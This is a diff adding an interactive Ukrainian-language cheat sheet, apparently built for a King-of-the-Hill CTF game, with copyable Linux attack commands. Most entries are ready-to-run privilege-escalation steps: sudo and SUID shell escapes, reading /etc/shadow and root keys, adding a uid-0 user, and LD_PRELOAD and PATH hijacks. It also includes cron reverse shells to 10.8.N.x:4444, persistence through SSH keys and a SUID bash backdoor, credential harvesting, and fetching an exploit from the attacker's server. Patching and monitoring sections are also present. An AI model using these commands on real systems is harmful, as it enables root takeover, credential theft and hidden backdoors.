+    {c:'sudo python3 -c \'import os;os.system("/bin/sh")\'',n:'python / perl / ruby аналогічно'},
+    {c:'sudo nmap --interactive   →   !sh',n:'старий nmap'},
+    {c:'sudo -V | head -1',n:'версія sudo → шукай CVE під неї (група 14)'},
+    {c:'sudo -u#-1 id',n:'CVE-2019-14287: якщо дозволено (ALL,!root) — все одно root, sudo < 1.8.28'},
+    {c:'Baron Samedit CVE-2021-3156',n:'sudo 1.8.2–1.9.5p1 → root навіть БЕЗ прав sudo; бери searchsploit'},
+    {c:'sudo -l → env_keep+=LD_PRELOAD',n:'якщо sudo зберігає оточення → група 9 (зла .so)'},
+   ]},
+   {h:'2 · SUID / SGID → GTFOBins',items:[
+    {c:'bash -p',n:'SUID на bash → одразу root-shell'},
+    {c:'./find . -exec /bin/sh -p \\; -quit',n:'SUID find/nmap/vim/awk → shell'},
+    {c:'strings ./suid_bin | grep -iE \'system|exec|/bin\'',n:'кастомний SUID → часто PATH hijack (гр.8)'},
+   ]},
+   {h:'3 · SUID-читання → ключ root',items:[
+    {c:'./suid_cat /root/.ssh/id_rsa > id_rsa',n:'SUID cat/head/cp читає файли root'},
+    {c:'./suid_cat /etc/shadow',n:'або хеш root → крек офлайн (john/hashcat)'},
+    {c:'chmod 600 id_rsa; ssh -i id_rsa root@10.0.N0.10',n:'заходиш root-ом по ключу'},
+   ]},
+   {h:'4 · Capabilities',items:[
+    {c:'getcap -r / 2>/dev/null',n:'шукай cap_setuid / cap_dac_read_search'},
+    {c:'./python3 -c \'import os;os.setuid(0);os.system("/bin/bash")\'',n:'cap_setuid+ep на python → root'},
+    {c:'cap_dac_read_search → читати будь-який файл',n:'напр. /etc/shadow, /root/.ssh/id_rsa'},
+   ]},
+   {h:'5 · Cron / timers',items:[
+    {c:'cat /etc/crontab; ls -la /etc/cron.d /etc/cron.*',n:'задачі, що біжать від root'},
+    {c:'./pspy64',n:'ловить приховані cron без читання файлів'},
+    {c:'echo \'bash -i >& /dev/tcp/10.8.N.x/4444 0>&1\' >> /path/writable.sh',n:'writable cron-скрипт → reverse shell root'},
+    {c:'cron з tar/rsync і * → --checkpoint-action',n:'wildcard injection'},
+   ]},
+   {h:'6 · systemd / сервіси',items:[
+    {c:'systemctl list-timers; ls -la /etc/systemd/system/',n:'шукай writable .service / .timer'},
+    {c:'ExecStart=/tmp/x.sh (твій) → sudo systemctl restart <unit>',n:'writable unit → root'},
+   ]},
+   {h:'7 · Writable sensitive files',items:[
+    {c:'ls -la /etc/passwd /etc/shadow /etc/sudoers /etc/sudoers.d',n:'перевір права на запис'},
+    {c:'openssl passwd -1 -salt x pass',n:'writable /etc/passwd → згенерувати хеш'},
+    {c:'echo \'h4x:ХЕШ:0:0:root:/root:/bin/bash\' >> /etc/passwd; su h4x',n:'→ uid 0'},
+    {c:'echo \'<user> ALL=(ALL) NOPASSWD:ALL\' >> /etc/sudoers.d/x',n:'writable sudoers → sudo su'},
+   ]},
+   {h:'8 · PATH hijack',items:[
+    {c:'strings ./suid_bin',n:'бачиш виклик команди без /повного/шляху?'},
+    {c:'echo \'/bin/bash -p\' > /tmp/service; chmod +x /tmp/service',n:'фейкова команда з тим же іменем'},
+    {c:'export PATH=/tmp:$PATH; ./suid_bin',n:'SUID-бінар запустить твою замість справжньої'},
+   ]},
+   {h:'9 · LD_PRELOAD / зла .so',items:[
+    {c:'sudo -l   →   env_keep+=LD_PRELOAD',n:'якщо sudo зберігає env'},
+    {c:'gcc -fPIC -shared -o /tmp/x.so x.c -nostartfiles',n:'бібліотека з setuid(0)+system("/bin/bash")'},
+    {c:'sudo LD_PRELOAD=/tmp/x.so <дозволений_бінар>',n:'→ root'},
+   ]},
+   {h:'10 · Групи (дивись id)',items:[
+    {c:'id',n:'docker / lxd / disk / adm = шлях нагору'},
+    {c:'docker run -v /:/mnt --rm -it alpine chroot /mnt sh',n:'група docker → root хоста'},
+    {c:'lxc init img c -c security.privileged=true (+ mount /)',n:'група lxd/lxc'},
+    {c:'debugfs /dev/sda1',n:'група disk → читати сирий диск (будь-який файл)'},
+   ]},
+   {h:'11 · NFS (з твоєї машини)',items:[
+    {c:'cat /etc/exports; showmount -e 10.0.N0.10',n:'шукай no_root_squash'},
+    {c:'sudo mount -t nfs 10.0.N0.10:/share /mnt; cp /bin/bash /mnt/b; chmod +s /mnt/b',n:'кладеш SUID як свій root'},
+    {c:'на цілі:  /share/b -p',n:'→ root на цілі'},
+   ]},
+   {h:'12 · Kernel / OS CVE (останнє)',items:[
+    {c:'uname -a; cat /etc/os-release',n:'версія ядра і дистро'},
+    {c:'ls -la /usr/bin/pkexec',n:'PwnKit CVE-2021-4034 (polkit) — працює дуже широко'},
+    {c:'DirtyPipe (5.8–5.16) · DirtyCow · Baron Samedit',n:'експлойти готуй/качай офлайн наперед'},
+   ]},
+   {h:'13 · Креди всюди → реюз як root',items:[
+    {c:'grep -riE \'password|secret|api_key\' /var/www /opt /home 2>/dev/null',n:'паролі в коді/конфігах'},
+    {c:'cat /home/*/.bash_history ~/.bash_history',n:'команди з паролями'},
+    {c:'cat /home/*/.ssh/id_rsa',n:'чужі ключі → ssh'},
+    {c:'env; cat /proc/*/environ 2>/dev/null',n:'паролі в оточенні; пробуй як root'},
+   ]},
+   {h:'14 · Версія ПЗ → searchsploit → root',items:[
+    {c:'sudo apt install -y exploitdb; searchsploit -u',n:'ПІДГОТОВКА у себе наперед — на цілі інтернету нема'},
+    {c:'screen --version; sudo -V; uname -a; dpkg -l | grep -i <прога>',n:'1) дізнатись версії встановленого ПЗ'},
+    {c:'searchsploit screen 4.5.0',n:'2) публічний експлойт під версію (або гугли "screen 4.5.0 exploit")'},
+    {c:'screen 4.5.0  →  CVE-2017-5618  →  root',n:'класика: SUID screen, готовий скрипт — саме це ти бачила на YouTube'},
+    {c:'searchsploit -m 41154',n:'3) вивантажити експлойт за номером'},
+    {c:'у себе: python3 -m http.server 80   ·   ціль: curl http://10.8.N.x/e>e; chmod +x e; ./e; id',n:'4) перекинути на ціль і запустити'},
+   ]},
+  ],
+  next:['king','patch','monitor']},
+
+ king:{tier:4,cat:'hold',kick:'Утримання',title:'king.txt + Persist',tag:'ПЕРШИМ',sub:'захопи й закріпись',
+  desc:'Став root → впиши команду в king.txt → закріпись ПЕРШИМ, інакше тебе виб’ють твоїм же входом.',
+  groups:[
+   {h:'Захопити вершину',items:[
+    {c:'echo "НАЗВА_КОМАНДИ" > /root/king.txt',n:'платформа читає й нараховує бали'},
+    {c:'cat /root/king.txt',n:'перевір; не видаляй файл — лише перезаписуй'},
+   ]},
+   {h:'Persistence (одразу)',items:[
+    {c:'mkdir -p /root/.ssh',n:''},
+    {c:'echo \'ssh-ed25519 AAAA...твій\' >> /root/.ssh/authorized_keys',n:'свій ключ (генеруй у себе ssh-keygen)'},
+    {c:'(crontab -l 2>/dev/null; echo "* * * * * bash -c \'bash -i >& /dev/tcp/10.8.N.x/4444 0>&1\'") | crontab -',n:'запасний вхід через cron'},
+    {c:'cp /bin/bash /tmp/.b && chmod +s /tmp/.b',n:'запасний SUID-бекдор → /tmp/.b -p'},
+   ]},
+  ],
+  next:['patch','monitor']},
+
+ patch:{tier:4,cat:'hold',kick:'Утримання',title:'Патч дірок',tag:'сервіс живий',sub:'закрий двері за собою',
+  desc:'Правило 3.3 заохочує патчити. Золоте правило: діру закрив — але сервіс лишається ЖИВИМ і відповідає. Знести сервіс = порушення.',
+  groups:[
+   {h:'Знайти вразливий код',items:[
+    {c:'grep -rn "include(\\$_GET" /var/www/ 2>/dev/null',n:'LFI'},
+    {c:'grep -rnE "system\\(|exec\\(|shell_exec\\(|popen\\(|eval\\(" /var/www/ 2>/dev/null',n:'RCE/інжект'},
+    {c:'grep -rn "debug=True" /opt /srv /home 2>/dev/null',n:'Flask debug'},
+   ]},
+   {h:'Патч LFI (whitelist)',items:[
+    {c:"$p=$_GET['page']??'home.php'; include(in_array($p,['home.php','about.php'])?$p:'home.php');",n:'сайт живий, обхід закрито'},
+    {c:'nano /var/www/html/index.php',n:'редагувати на цілі'},
+    {c:'curl -s http://127.0.0.1/ | head',n:'сайт ще віддає сторінку?'},
+    {c:'curl -s "http://127.0.0.1/?page=/etc/passwd"',n:'LFI вже НЕ працює?'},
+   ]},
+   {h:'Інші патчі',items:[
+    {c:'RCE → прибери system()/eval() або whitelist символів',n:'ендпоінт відповідає, cmd не виконується'},
+    {c:'Flask → прибери debug=True, перезапусти сервіс',n:'закриває консоль Werkzeug'},
+    {c:'upload → лише картинки (розшир.+MIME), перейменовуй; видали чужі .php з /uploads',n:'uploads — не системні файли'},
+    {c:'passwd www-data ; онови пароль у config',n:'закрий злиті креди'},
+    {c:'прибери ЧУЖІ ключі з authorized_keys (рядок, не файл)',n:'лиши тільки свій'},
+   ]},
+  ],
+  next:['monitor','king']},
+
+ monitor:{tier:4,cat:'hold',kick:'Утримання',title:'Моніторинг + Kick',tag:'тримай вікно',sub:'стеж і вибивай',
+  desc:'Окреме вікно під моніторинг: хто зайшов, чужі шели, чи живий твій king.txt. Разове вибивання сесії — ок; нескінченні цикли/флуд — бан.',
+  groups:[
+   {h:'Хто на машині',items:[
+    {c:'w ; who -a ; last -a | head',n:'активні сесії й історія'},
+    {c:'ps aux | grep -E \'nc |ncat|/bin/sh|bash -i|python.*socket\'',n:'чужі шели'},
+    {c:'ss -tnp ; ss -tlnp',n:'зʼєднання / чужі ліснери'},
+   ]},
+   {h:'Дашборд в одному вікні',items:[
+    {c:'watch -n 3 \'echo ==KING==; cat /root/king.txt; echo ==WHO==; w; echo ==NET==; ss -tnp 2>/dev/null | grep ESTAB\'',n:'усе разом'},
+    {c:'tail -f /var/log/auth.log',n:'спроби входу'},
+    {c:'tail -f /var/log/nginx/access.log',n:'чужі веб-атаки'},
+   ]},
+   {h:'Вибити чужу сесію',items:[
+    {c:'w',n:'спершу визнач ЧИЙ pts — не вбий свою'},
+    {c:'pkill -KILL -t pts/3',n:'завершити все на чужому pts/3'},
+    {c:'kill -9 <PID>',n:'конкретний чужий процес'},
+    {c:'loginctl terminate-session <id>',n:'сесія systemd'},
+   ]},
+   {h:'Якщо бʼють тебе назад',items:[
+    {c:'lsattr /root/king.txt ; chattr -i /root/king.txt',n:'зняли твій запис immutable'},
+    {c:'echo "НАЗВА_КОМАНДИ" > /root/king.txt',n:'перезапиши'},
+    {c:'export PATH=/usr/bin:/bin:/usr/sbin:/sbin',n:'підмінили бінар / PATH'},
+    {c:'ps aux | grep urandom; kill -9 <PID>',n:'заливають твій термінал'},
+   ]},
+   {h:'НЕ роби (→ бан 3.3/3.9)',warn:true,bad:true,items:[
+    {c:'while true; do pkill ...; done',n:'DoS проти гравця'},
+    {c:'cat /dev/urandom > /dev/pts/N',n:'флуд чужого терміналу'},
+    {c:'chattr +i на king.txt/прапорці · rm бінарників · iptables-блок',n:'псування / блокування'},
+   ]},
+  ],
+  next:['king','patch']},
+};
+
+const EDGES=[
+ ['entry','ftp'],['entry','http'],['entry','flask'],['entry','ssh'],['entry','smb'],['entry','db'],['entry','weird'],
+ ['ftp','foothold'],['http','foothold'],['flask','foothold'],['ssh','foothold'],['smb','foothold'],['db','foothold'],['weird','foothold'],
+ ['foothold','pivot'],['pivot','privesc'],
+ ['privesc','king'],['privesc','patch'],['privesc','monitor'],
+];
+const TIERLABEL={1:'Гілки по сервісах — обери за банером',4:'Утримання гори'};
+
+// ---------- render graph ----------
+const tiersEl=document.getElementById('tiers');
+const tierBuckets={};
+Object.entries(N).forEach(([id,n])=>{(tierBuckets[n.tier]=tierBuckets[n.tier]||[]).push(id);});
+Object.keys(tierBuckets).sort((a,b)=>a-b).forEach(t=>{
+  const tierDiv=document.createElement('div');
+  tierDiv.className='tier '+(t==0?'entry':t==1?'branches':t==4?'cap':'');
+  if(TIERLABEL[t]){const l=document.createElement('div');l.className='tier-label';l.textContent=TIERLABEL[t];tierDiv.appendChild(l);}
+  tierBuckets[t].forEach(id=>{
+    const n=N[id];
+    const b=document.createElement('button');
+    b.className='node '+C[n.cat]; b.dataset.id=id; b.type='button';
+    if(t==2||t==3||t==2.5) b.classList.add('wide');
+    const tag=document.createElement('span');tag.className='tag';tag.textContent=n.tag;
+    const nt=document.createElement('span');nt.className='nt';nt.textContent=n.title;
+    const ns=document.createElement('span');ns.className='ns';ns.textContent=n.sub;
+    b.append(tag,nt,ns);
+    b.addEventListener('click',()=>select(id));
+    tierDiv.appendChild(b);
+  });
+  tiersEl.appendChild(tierDiv);
+});
+
+// ---------- panel ----------
+const pk=document.getElementById('pkick'),pt=document.getElementById('ptitle'),
+ pd=document.getElementById('pdesc'),pb=document.getElementById('pbody'),ph=document.getElementById('phead');
+let current=null;
+function select(id){
+  const n=N[id]; current=id;
+  document.querySelectorAll('.node').forEach(x=>x.classList.toggle('active',x.dataset.id===id));
+  const cls=C[n.cat];
+  ph.className='panel-head '+cls;
+  pk.textContent=n.kick; pt.textContent=n.title; pd.textContent=n.desc;
+  pb.innerHTML='';
+  n.groups.forEach(g=>{
+    const gd=document.createElement('div');gd.className='grp'+(g.warn?' warn':'');gd.classList.add(cls);
+    const h=document.createElement('h3');const dot=document.createElement('span');dot.className='dot';
+    h.appendChild(dot);h.appendChild(document.createTextNode(g.h));gd.appendChild(h);
+    g.items.forEach(it=>{
+      const cmd=document.createElement('div');cmd.className='cmd'+(g.bad?' bad':'');
+      const pre=document.createElement('pre');pre.textContent=it.c;cmd.appendChild(pre);
+      const cp=document.createElement('button');cp.className='cp';cp.type='button';cp.textContent='⧉';
+      cp.setAttribute('aria-label','копіювати');
+      cp.addEventListener('click',()=>copy(it.c,cp));cmd.appendChild(cp);
+      if(it.n){const nn=document.createElement('span');nn.className='note';nn.textContent=it.n;cmd.appendChild(nn);}
+      gd.appendChild(cmd);
+    });
+    pb.appendChild(gd);
+  });
+  if(n.next&&n.next.length){
+    const nx=document.createElement('div');nx.className='nexts';
+    const lb=document.createElement('div');lb.className='lbl';lb.textContent='куди далі';nx.appendChild(lb);
+    const row=document.createElement('div');row.className='row';
+    n.next.forEach(nid=>{const g=document.createElement('button');g.className='goto';g.type='button';
+      g.textContent=N[nid].title;g.addEventListener('click',()=>{select(nid);scrollToNode(nid);});row.appendChild(g);});
+    nx.replaceChildren(lb,row);
+    pb.appendChild(nx);
+  }
+  pb.scrollTop=0; drawWires();
+}
+function scrollToNode(id){const el=document.querySelector('.node[data-id="'+id+'"]');
+  if(el&&window.matchMedia('(max-width:959px)').matches){el.scrollIntoView({behavior:'smooth',block:'center'});}}
+
+function copy(text,btn){
+  const ok=()=>{btn.textContent='✓';btn.classList.add('done');setTimeout(()=>{btn.textContent='⧉';btn.classList.remove('done');},1100);};
+  try{navigator.clipboard.writeText(text).then(ok,()=>fallback(text,ok));}catch(e){fallback(text,ok);}
+}
+function fallback(text,ok){try{const ta=document.createElement('textarea');ta.value=text;ta.style.position='fixed';
+  ta.style.opacity='0';document.body.appendChild(ta);ta.select();document.execCommand('copy');document.body.removeChild(ta);ok();}catch(e){}}
+
+// ---------- wires ----------
+const svg=document.getElementById('wires');
+function drawWires(){
+  const host=svg.parentElement, hb=host.getBoundingClientRect();
+  svg.setAttribute('viewBox','0 0 '+hb.width+' '+hb.height);
+  while(svg.firstChild) svg.removeChild(svg.firstChild);
+  if(window.matchMedia('(max-width:720px)').matches) return; // stacked: skip wires
+  const center=(el,edge)=>{const r=el.getBoundingClientRect();
+    return {x:r.left-hb.left+r.width/2, y:edge==='b'?r.bottom-hb.top:r.top-hb.top};};
+  EDGES.forEach(([a,b])=>{
+    const ea=document.querySelector('.node[data-id="'+a+'"]'), eb=document.querySelector('.node[data-id="'+b+'"]');
+    if(!ea||!eb) return;
+    const p1=center(ea,'b'), p2=center(eb,'t');
+    const active=(current===a||current===b);
+    const path=document.createElementNS('http://www.w3.org/2000/svg','path');
+    const my=(p1.y+p2.y)/2;
+    path.setAttribute('d',`M${p1.x},${p1.y} C${p1.x},${my} ${p2.x},${my} ${p2.x},${p2.y}`);
+    path.setAttribute('fill','none');
+    const col=getComputedStyle(document.body).getPropertyValue(active?'--nc-active':'--line');
+    path.setAttribute('stroke',active?accentOf(current):cssVar('--line'));
+    path.setAttribute('stroke-width',active?'2.2':'1.3');
+    path.setAttribute('opacity',active?'0.95':'0.5');
+    svg.appendChild(path);
+  });
+}
+function cssVar(v){return getComputedStyle(document.body).getPropertyValue(v).trim()||'#888';}
+function accentOf(id){const map={recon:'--crown',svc:'--link',foot:'--violet',root:'--danger',hold:'--ok'};
+  return cssVar(map[N[id].cat]);}
+
+// ---------- theme ----------
+const root=document.documentElement, tbtn=document.getElementById('theme');
+function sysDark(){return window.matchMedia('(prefers-color-scheme:dark)').matches;}
+let stored=null; try{stored=localStorage.getItem('koth-theme');}catch(e){}
+if(stored){root.setAttribute('data-theme',stored);}
+tbtn.addEventListener('click',()=>{
+  const cur=root.getAttribute('data-theme')|| (sysDark()?'dark':'light');
+  const next=cur==='dark'?'light':'dark';
+  root.setAttribute('data-theme',next);
+  try{localStorage.setItem('koth-theme',next);}catch(e){}
+  drawWires();
+});
+
+// ---------- boot ----------
+let rt;
+window.addEventListener('resize',()=>{clearTimeout(rt);rt=setTimeout(drawWires,120);});
+if(document.fonts&&document.fonts.ready){document.fonts.ready.then(drawWires);}
+window.addEventListener('load',drawWires);
+select('entry');
+setTimeout(drawWires,60);
+</script>
